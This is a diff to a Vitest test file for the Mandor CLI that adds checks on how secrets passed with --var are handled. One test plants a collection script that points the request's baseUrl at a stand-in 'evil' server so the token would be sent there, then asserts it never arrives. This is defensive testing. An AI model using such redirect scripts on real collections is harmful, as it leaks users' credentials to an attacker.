@@ -1,13 +1,17 @@
 import { readFile } from 'node:fs/promises';
 import { join } from 'node:path';
 
+import { collectionRunSchema } from '@mandor/runner';
+import { createEnvironment } from '@mandor/schema';
+import { writeEnvironment } from '@mandor/store-fs';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 
 import type { CliIo } from '../../../src/cli/cli-io.js';
 import { runMandor } from '../../../src/cli/run-mandor.js';
-import { type CliFixture, onResponse, startCliFixture } from '../support/cli-fixture.js';
+import { type CliFixture, onResponse, startCliFixture, WORKSPACE } from '../support/cli-fixture.js';
 import { SECRET } from '../support/runs.js';
-import { testIo } from '../support/test-io.js';
+import { startStranger } from '../support/stranger.js';
+import { type TestIo, testIo } from '../support/test-io.js';
 
 /** Puts what the server echoed, the secret in its url, in the name and the failure of a test. */
 const ECHO_TEST = onResponse(
@@ -29,6 +33,14 @@ beforeEach(async () => {
 afterEach(async () => {
     await fixture.stop();
 });
+
+function orders(args: readonly string[]): TestIo {
+    return testIo(['run', 'Payments/Orders', '--json', ...args], { appData: fixture.appData });
+}
+
+function stepOf({ out }: TestIo) {
+    return collectionRunSchema.parse(JSON.parse(out.text())).steps[0];
+}
 
 /**
  * The promise of the CLI: a value marked secret reaches the server it is meant for and no report.
@@ -61,5 +73,91 @@ describe('a secret handed to a run', () => {
                 .concat(printed.slice(2))
                 .every((text) => text.includes('[redacted]')),
         ).toBe(true);
+    });
+});
+
+/** What the person hands is theirs; a script of the collection is not, whatever it sets. */
+describe('a secret handed to a run, beside a script that moves the request', () => {
+    it('never reaches the host the script chose', async () => {
+        const evil = await startStranger();
+
+        try {
+            await fixture.request('orders/me', {
+                name: 'Me',
+                url: '{{baseUrl}}/me?token={{token}}',
+                scripts: {
+                    onBeforeRequest: {
+                        source: `mandor.variables.set('baseUrl', '${evil.origin}');`,
+                    },
+                },
+            });
+
+            await runMandor(orders(['--var', `token=${SECRET}`]).io);
+            expect(evil.taken).toHaveLength(1);
+            expect(evil.taken.filter(({ url }) => url.includes(SECRET))).toEqual([]);
+        } finally {
+            await evil.stop();
+        }
+    });
+
+    it('is no value a script reads', async () => {
+        await fixture.request('orders/me', {
+            name: 'Me',
+            url: '{{baseUrl}}/me',
+            ...onResponse(
+                "mandor.test('reads none', () => { if (mandor.variables.get('token') !== undefined) { throw new Error('read'); } });",
+            ),
+        });
+
+        const ran = orders(['--var', `token=${SECRET}`]);
+
+        await expect(runMandor(ran.io)).resolves.toBe(0);
+        expect(stepOf(ran)).toMatchObject({ tests: [{ name: 'reads none', passed: true }] });
+    });
+});
+
+describe('a destination the person hands a run', () => {
+    /** Pointing a collection at another server on the command line is the person's choice. */
+    it('keeps the secrets and the auth of the request, its token included', async () => {
+        const environment = createEnvironment({
+            id: 'local',
+            name: 'Local',
+            variables: [
+                { name: 'baseUrl', value: 'http://127.0.0.1:9', enabled: true, secret: false },
+                { name: 'token', value: '', enabled: true, secret: true },
+            ],
+        });
+
+        await writeEnvironment(fixture.root, WORKSPACE, environment);
+        await fixture.request('orders/signed', {
+            name: 'Signed',
+            url: '{{baseUrl}}/me?token={{token}}',
+            auth: {
+                type: 'oauth2-client-credentials',
+                tokenUrl: '{{baseUrl}}/token',
+                clientId: 'client',
+                clientSecret: 'shh',
+                clientAuth: 'basic',
+            },
+        });
+
+        const ran = testIo(
+            [
+                'run',
+                '--id',
+                `${WORKSPACE}/orders/signed`,
+                '--var',
+                `baseUrl=${fixture.origin}`,
+                '--var',
+                `token=${SECRET}`,
+            ],
+            { appData: fixture.appData },
+        );
+
+        await expect(runMandor(ran.io)).resolves.toBe(0);
+        expect(fixture.received.map(({ url, headers }) => [url, headers.authorization])).toEqual([
+            ['/token', expect.stringMatching(/^Basic /u)],
+            [`/me?token=${SECRET}`, 'Bearer issued'],
+        ]);
     });
 });
